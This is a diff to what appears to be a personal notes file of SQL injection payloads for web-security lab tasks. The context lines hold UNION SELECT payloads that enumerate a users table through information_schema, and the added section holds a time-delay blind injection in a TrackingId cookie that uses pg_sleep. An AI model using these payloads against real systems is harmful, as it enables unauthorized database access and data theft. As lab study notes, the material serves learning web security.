@@ -43,6 +43,12 @@ setting category to +UNION+SELECT+NULL,NULL--
 3. '+UNION+SELECT+column_name,+NULL+FROM+information_schema.columns+WHERE+table_name='users_abcdef'--
 '''
 
+## Task: Blind SQL injection with time delays and information retrieval
+'''
+Blind SQL injection with time delays and information retrieval
+Cookie: TrackingId=MDD'||pg_sleep(10)--    - Gives a 10sec delay if page is opend to time delay injection
+'''
+
 ## Other injections
 
 | Task | Injection | More |
